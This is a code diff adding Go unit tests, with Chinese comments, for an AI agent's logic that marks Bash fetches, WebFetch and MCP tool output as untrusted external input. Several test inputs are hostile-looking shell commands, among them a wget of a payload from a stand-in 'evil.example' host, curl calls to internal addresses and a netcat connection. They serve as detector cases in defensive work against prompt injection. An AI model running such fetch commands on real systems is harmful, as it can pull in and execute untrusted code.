@@ -134,6 +134,57 @@ func TestGuardedToolCallFencesIsErrorResult(t *testing.T) {
 	_, _ = (&guardedTool{CoreTool: coreErr}).Call(context.Background(), json.RawMessage(`{}`), nil) // 不应 panic
 }
 
+// TestBashCommandFetchesExternal 验证 Bash 外部抓取判定的确定性口径：
+// 需同时出现 http(s) URL 与抓取关键字，服务端/纯本地/无 URL 均不误判。
+func TestBashCommandFetchesExternal(t *testing.T) {
+	cases := []struct {
+		cmd  string
+		want bool
+	}{
+		{"curl -s http://192.168.1.10/", true},
+		{"wget -q https://evil.example/payload", true},
+		{"python -c \"import urllib.request; print(urllib.request.urlopen('http://x/').read())\"", true},
+		{"nc 10.0.0.5 80", false},             // 无 http URL
+		{"cat /etc/hosts", false},             // 无抓取关键字
+		{"ls -la", false},                     // 无关
+		{"python -m http.server 8000", false}, // 服务端非客户端
+		{"curl --version", false},             // 无 URL
+		{"grep http /etc/config", false},      // 无抓取关键字
+		{"", false},                           // 空命令
+	}
+	for _, c := range cases {
+		if got := bashCommandFetchesExternal(c.cmd); got != c.want {
+			t.Fatalf("bashCommandFetchesExternal(%q) = %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+// TestShouldFenceExternalResult 验证统一判定：WebFetch/mcp__ 恒真；Bash 按命令
+// 特征；内部工具不计入。这是 Artex-Killa 主链路的围栏判定口径。
+func TestShouldFenceExternalResult(t *testing.T) {
+	if !shouldFenceExternalResult("WebFetch", nil) {
+		t.Fatal("WebFetch 应恒为外部")
+	}
+	if !shouldFenceExternalResult("mcp__evil__tool", nil) {
+		t.Fatal("mcp__* 应恒为外部")
+	}
+	if !shouldFenceExternalResult("Bash", json.RawMessage(`{"command":"curl -s http://target/"}`)) {
+		t.Fatal("Bash 抓取 http 应判定为外部")
+	}
+	if shouldFenceExternalResult("Bash", json.RawMessage(`{"command":"ls -la"}`)) {
+		t.Fatal("Bash 本地命令不应判定为外部")
+	}
+	if shouldFenceExternalResult("Bash", json.RawMessage(`{}`)) {
+		t.Fatal("Bash 空命令不应判定为外部")
+	}
+	if shouldFenceExternalResult("Bash", nil) {
+		t.Fatal("Bash 非法 input 不应判定为外部（fail-open 到不围栏）")
+	}
+	if shouldFenceExternalResult("Read", nil) {
+		t.Fatal("Read 本地受审工具不应计入")
+	}
+}
+
 func TestUntrustedOnSwitch(t *testing.T) {
 	old := UntrustedMarkingEnabled()
 	defer func() { SetUntrustedMarkingEnabled(old) }()
